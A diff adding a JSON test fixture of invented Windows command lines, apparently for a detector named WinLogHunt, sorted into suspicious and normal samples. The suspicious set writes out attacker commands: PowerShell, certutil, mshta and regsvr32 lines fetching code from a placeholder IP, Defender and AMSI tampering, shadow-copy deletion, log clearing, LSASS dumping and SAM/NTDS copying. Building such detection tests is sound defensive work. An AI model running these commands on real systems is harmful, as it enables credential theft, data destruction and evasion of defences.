@@ -1,0 +1,119 @@
+{
+  "_note": "Invented commands for the tests. They are only read as text and never run. They are kept out of the script because Windows records script text, and WinLogHunt would then report its own tests.",
+  "suspicious": {
+    "encoded-powershell": {
+      "kind": "command",
+      "text": "powershell.exe -nop -w hidden -enc {encoded}",
+      "encoded": "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a')"
+    },
+    "download-and-run": {
+      "kind": "command",
+      "text": "powershell -c \"iex (iwr http://198.51.100.7/a)\""
+    },
+    "amsi-tamper": {
+      "kind": "command",
+      "text": "powershell [Ref].Assembly.GetType(\"System.Management.Automation.AmsiUtils\")"
+    },
+    "backup-destruction": {
+      "kind": "command",
+      "text": "cmd /c vssadmin.exe delete shadows /all /quiet"
+    },
+    "log-clearing-command": {
+      "kind": "command",
+      "text": "wevtutil cl Security"
+    },
+    "lsass-access": {
+      "kind": "command",
+      "text": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\x.dmp full"
+    },
+    "registry-hive-copy": {
+      "kind": "command",
+      "text": "reg.exe save HKLM\\SAM C:\\x.hiv"
+    },
+    "domain-database-copy": {
+      "kind": "command",
+      "text": "ntdsutil \"ac i ntds\" \"ifm\" \"create full c:\\x\" q q"
+    },
+    "certutil-abuse": {
+      "kind": "command",
+      "text": "certutil.exe -urlcache -split -f http://198.51.100.7/a a.exe"
+    },
+    "bits-download": {
+      "kind": "command",
+      "text": "bitsadmin /transfer job http://198.51.100.7/a C:\\a.exe"
+    },
+    "mshta-remote": {
+      "kind": "command",
+      "text": "mshta.exe http://198.51.100.7/a.hta"
+    },
+    "regsvr32-remote": {
+      "kind": "command",
+      "text": "regsvr32 /s /n /u /i:http://198.51.100.7/a.sct scrobj.dll"
+    },
+    "rundll32-unusual": {
+      "kind": "command",
+      "text": "rundll32.exe C:\\Users\\bob\\AppData\\Local\\Temp\\a.dll,Start"
+    },
+    "defender-tamper": {
+      "kind": "command",
+      "text": "powershell Set-MpPreference -DisableRealtimeMonitoring $true"
+    },
+    "firewall-off": {
+      "kind": "command",
+      "text": "netsh advfirewall set allprofiles state off"
+    },
+    "admin-added-by-command": {
+      "kind": "command",
+      "text": "net localgroup administrators helper /add"
+    },
+    "user-added-by-command": {
+      "kind": "command",
+      "text": "net user helper Example-1 /add"
+    },
+    "remote-execution-tool": {
+      "kind": "service",
+      "text": "C:\\Windows\\PSEXESVC.exe"
+    },
+    "wmi-remote-process": {
+      "kind": "command",
+      "text": "wmic /node:PC02 process call create \"cmd\""
+    },
+    "remote-access-tool": {
+      "kind": "service",
+      "text": "\"C:\\Program Files\\AnyDesk\\AnyDesk.exe\" --service"
+    },
+    "service-shell": {
+      "kind": "service",
+      "text": "%COMSPEC% /Q /c echo x"
+    },
+    "user-writable-path": {
+      "kind": "service",
+      "text": "C:\\Users\\Public\\a.exe"
+    },
+    "admin-share-service": {
+      "kind": "service",
+      "text": "\\\\127.0.0.1\\ADMIN$\\a.exe"
+    }
+  },
+  "normal": [
+    "powershell.exe -ExecutionPolicy Bypass -File C:\\Scripts\\backup.ps1",
+    "powershell -Command Get-Service",
+    "vssadmin list shadows",
+    "wevtutil qe Security /c:5",
+    "reg query HKLM\\SOFTWARE\\Microsoft",
+    "reg export HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip C:\\t.reg",
+    "certutil -hashfile C:\\a.iso SHA256",
+    "netsh advfirewall show allprofiles",
+    "net user bob",
+    "net localgroup administrators",
+    "rundll32.exe shell32.dll,Control_RunDLL",
+    "regsvr32 /s C:\\Windows\\System32\\msxml3.dll",
+    "C:\\Windows\\system32\\svchost.exe -k netsvcs -p",
+    "powershell Set-MpPreference -DisableRealtimeMonitoring $false",
+    "bcdedit /enum"
+  ],
+  "split_script": [
+    "vssad",
+    "min delete shadows /all"
+  ]
+}
